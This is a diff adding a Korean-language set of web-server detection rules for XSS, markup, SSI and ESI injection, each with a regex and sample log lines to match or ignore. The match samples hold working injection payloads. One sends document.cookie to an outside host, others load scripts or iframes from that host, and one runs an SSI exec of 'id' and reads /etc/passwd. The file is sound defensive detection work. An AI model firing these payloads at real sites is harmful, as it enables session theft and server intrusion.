@@ -1,0 +1,239 @@
+# 웹 공격: XSS(스크립트 삽입) 및 마크업 주입
+# SelS 자체 작성 규칙 (공개된 공격 기법 설명을 바탕으로 직접 작성)
+area: web-attack
+defaults:
+  logsource: {category: webserver}
+  tags: [attack.initial_access, attack.t1189]
+rules:
+- key: wa-xss-script-tag
+  title: 주소에 <script> 태그를 넣는 XSS(스크립트 삽입) 시도
+  description: 파라미터에 <script> 태그를 넣어 다른 사용자의 브라우저에서 공격자 스크립트가 실행되게 하려는 시도. 로그인 정보·쿠키 탈취에 쓰인다.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)<\s*/?\s*script[\s>/]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /c?m=%253Cscript%2520src=//198.51.100.9/x.js%253E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /static/js/script.min.js HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=script+%EC%9E%91%EC%84%B1%EB%B2%95 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-event-handler
+  title: HTML 태그 이벤트 속성(onerror, onload 등)을 이용한 XSS
+  description: <img src=x onerror=...> 처럼 태그의 이벤트 속성으로 스크립트를 실행시키는 XSS 변형. <script> 를 막는 필터를 피할 때 자주 쓴다.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)<\s*(img|image|body|video|audio|iframe|input|details|marquee|object|embed|a|div|select|textarea|style|link|form|button|math|frameset|source|track)\b[^>]*?[\s/\"'']on(error|load|focus|blur|toggle|mouseover|mouseenter|click|start|begin|pageshow|animationstart|transitionend|input|change|wheel|pointerover)\s*='}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=%3Cimg%20src=x%20onerror=alert(document.domain)%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?name=%3Cdetails/open/ontoggle=confirm(1)%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=onerror+handler+tutorial HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /img?src=banner.png&alt=onload HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-svg-onload
+  title: SVG 태그 onload 를 이용한 XSS
+  description: <svg onload=...> 는 짧고 필터에 잘 걸리지 않아 XSS 탐색에 많이 쓰이는 형태다.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)<\s*svg[\s/][^>]*?on\w+\s*='}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=%3Csvg/onload=alert(1)%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=%3Csvg+onload%3Dprompt%601%60%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /icons/logo.svg?onload=1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=svg+icon+onload+event HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-javascript-uri
+  title: 'javascript: 주소를 파라미터에 넣는 XSS'
+  description: '링크나 이동 주소 파라미터에 javascript: 를 넣어, 사용자가 누르면 스크립트가 실행되게 하는 시도.'
+  level: high
+  detection:
+    sel: {cs-uri-query|re: '(?i)(=|\(|\[|\"|'')\s*(java|vb|live)[\s/]*script\s*:\s*(alert|prompt|confirm|eval|fetch|document|window|location|top|self|parent|this|void|import|atob|settimeout|\(|/|\[|%|''|\"|`|\w+\s*\()'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /go?url=javascript:alert(document.cookie) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /r?next=%20JaVaScRiPt%3Aeval(name) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=javascript+tutorial HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /books?topic=javascript-basics HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /books?title=JavaScript:+The+Good+Parts HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-data-uri-html
+  title: data:text/html 주소를 이용한 XSS
+  description: data:text/html;base64,... 형태로 HTML·스크립트를 통째로 담아 브라우저가 실행하게 하는 우회 기법.
+  level: high
+  detection:
+    sel: {cs-uri-query|re: '(?i)data\s*:\s*(text/html|image/svg\+xml|application/xhtml)\s*[;,]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /go?url=data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg== HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /frame?src=data:text/html,%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /img?src=data:image/png;base64,iVBORw0KGgo HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=data+text+html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-cookie-theft
+  title: document.cookie 를 빼돌리는 XSS
+  description: 주입한 스크립트로 document.cookie(로그인 세션 쿠키)를 읽어 공격자 서버로 보내려는 시도. 세션 탈취로 계정이 넘어갈 수 있다.
+  level: high
+  tags: [attack.credential_access, attack.t1539]
+  detection:
+    sel: {c-uri|re: '(?i)document\s*\.\s*cookie|document\s*\[\s*[''\"]cookie[''\"]\s*\]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /c?m=%3Cscript%3Enew%20Image().src=''//198.51.100.9/?c=''%2Bdocument.cookie%3C/script%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=document+cookie+%EC%84%A4%EC%A0%95 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /faq/cookie-policy HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-alert-probe
+  title: alert/prompt/confirm 호출로 XSS 가능 여부를 떠보는 탐색
+  description: alert(1), prompt(1) 같은 짧은 스크립트를 넣어 화면에 경고창이 뜨는지 확인하는 XSS 사전 탐색.
+  level: medium
+  detection:
+    sel: {c-uri|re: '(?i)[\s(=;:''\"`>/]\b(alert|prompt|confirm)\s*(\(|`)\s*(\d+|document\.\w+|window\.\w+|origin|[''\"`/][^''\"`]{0,20}[''\"`/])\s*(\)|`)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=%22%3E%3Cb%20onclick=alert(1)%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s='';confirm`1`;// HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /settings?tab=alert&mode=1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /help?q=alert+settings+(1) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-js-obfuscation
+  title: String.fromCharCode·atob 로 숨긴 스크립트 주입
+  description: String.fromCharCode, atob, eval(unescape(...)) 로 악성 스크립트를 숫자나 base64 로 감춰 필터를 피하는 XSS 변형.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)(string\s*\.\s*fromcharcode\s*\(\s*\d|\beval\s*\(\s*(atob|unescape|decodeuricomponent|string\.fromcharcode|location|name)\b|\bnew\s+function\s*\(|\bsettimeout\s*\(\s*[''\"`]|\batob\s*\(\s*[''\"])'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=%3Cimg%20src=x%20onerror=eval(atob(''YWxlcnQoMSk=''))%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=String.fromCharCode(97,108,101,114,116) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=fromcharcode+function HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /blog/eval-in-javascript HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-html-entity-encoded-tag
+  title: HTML 엔티티·이스케이프로 감춘 태그 주입
+  description: '&#x3c;script, \x3cimg, \u003csvg 처럼 < 기호를 다른 표기로 바꿔 필터를 피한 뒤 태그를 주입하려는 시도.'
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)(&#x0*3c;?|&#0*60;?|&lt;|\\x3c|\\u003c|\\u00253c)\s*/?\s*(script|img|svg|iframe|body|details|object|embed)\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=%26%23x3c%3Bscript%26%23x3e%3Balert(1) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=\u003cimg%20src=x%20onerror=alert(1)\u003e HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=%26lt%3B3+%ED%95%98%ED%8A%B8 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=a%26%23x3c%3Bb HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-iframe-injection
+  title: iframe 태그로 외부 페이지·스크립트를 끼워 넣는 시도
+  description: 파라미터에 <iframe src=...> 를 넣어 피싱 페이지나 악성 주소를 정상 사이트 안에 띄우려는 시도.
+  level: medium
+  tags: [attack.t1189]
+  detection:
+    sel: {c-uri|re: '(?i)<\s*(iframe|frame|embed|object)\b[^>]*\b(src|data)\s*='}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /c?m=%3Ciframe%20src=//198.51.100.9/p.html%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=iframe+src+attribute HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /embed/iframe.html?src=video1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-client-template-injection
+  title: 클라이언트 템플릿 표현식 ({{constructor.constructor}}) 주입
+  description: AngularJS·Vue 같은 화면 템플릿 문법에 constructor.constructor('...')() 를 넣어 스크립트를 실행하려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\{\{[^}]*(constructor\s*\.\s*constructor|\$on\s*\.\s*constructor|\$eval\s*\(|tostring\s*\(\s*\)\s*\.\s*constructor)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?name=%7B%7Bconstructor.constructor(''alert(1)'')()%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?name=%7B%7Busername%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=constructor+pattern HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-meta-refresh
+  title: meta refresh 태그 주입으로 강제 이동
+  description: <meta http-equiv=refresh content=0;url=...> 를 넣어 방문자를 피싱 사이트로 자동 이동시키려는 시도.
+  level: medium
+  tags: [attack.t1189]
+  detection:
+    sel: {c-uri|re: '(?i)<\s*meta\b[^>]*http-equiv\s*=\s*[''\"]?\s*refresh'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /c?m=%3Cmeta%20http-equiv=refresh%20content=0;url=//198.51.100.9/%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=meta+http-equiv+refresh HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-attribute-breakout
+  title: 따옴표·꺾쇠로 속성을 닫고 새 태그를 여는 XSS
+  description: '"><img ...> 처럼 기존 HTML 속성을 강제로 닫고 새 태그를 시작하는, 반사형 XSS 의 전형적인 형태.'
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)[''\"]\s*/?\s*>\s*<\s*/?\s*(script|img|svg|iframe|body|details|a|input|video|audio|math|style|marquee|object)\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=%22%3E%3Csvg/onload=alert(1)%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?id=x''%3E%3Cscript%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=%22%EC%82%AC%EA%B3%BC%22+%EA%B0%80%EA%B2%A9 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=a%3Eb HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-css-expression
+  title: CSS expression/-moz-binding 을 이용한 오래된 XSS 변형
+  description: style 안에 expression(...) 이나 -moz-binding, behavior:url() 을 넣어 구형 브라우저에서 스크립트를 실행하려는 시도.
+  level: low
+  detection:
+    sel: {c-uri|re: '(?i)(style\s*=[^>]*expression\s*\(|-moz-binding\s*:|behavior\s*:\s*url\s*\(|@import\s+[''\"]?\s*javascript:)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /c?m=%3Cdiv%20style=%22width:expression(alert(1))%22%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /css?q=css+expression+guide HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-xss-in-useragent
+  title: User-Agent 헤더에 넣은 스크립트 삽입(저장형 XSS)
+  description: 브라우저 정보 칸에 <script> 등을 넣어, 접속 기록을 보여 주는 관리자 화면에서 스크립트가 실행되게 하려는 공격.
+  level: high
+  detection:
+    sel: {c-useragent|re: '(?i)<\s*(script|img|svg|iframe)\b|javascript:|on(error|load)\s*='}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "<script>alert(1)</script>"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0 <img src=x onerror=fetch(''//198.51.100.9'')>"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 KAKAOTALK 10.9.0"'}
+- key: wa-ssi-injection
+  title: SSI 지시문(<!--#exec) 주입
+  description: 서버 측 포함(SSI) 기능의 <!--#exec cmd=...--> 를 입력값에 넣어 서버 명령을 실행하거나 파일을 읽으려는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {c-uri|re: '(?i)<!--\s*#\s*(exec|include|echo|config|printenv|fsize)\s+\w+\s*='}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?name=%3C!--%23exec%20cmd=%22id%22--%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x=%3C!--%23include%20virtual=%22/etc/passwd%22--%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?name=%3C!--+comment+--%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-esi-injection
+  title: ESI 태그(<esi:include) 주입
+  description: 캐시 서버가 처리하는 ESI 태그를 입력값에 넣어 내부 페이지를 끌어오거나 쿠키를 빼내려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)<\s*esi\s*:\s*(include|vars|debug|inline|choose)\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x=%3Cesi:include%20src=http://198.51.100.9/%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=esi+include+cache HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
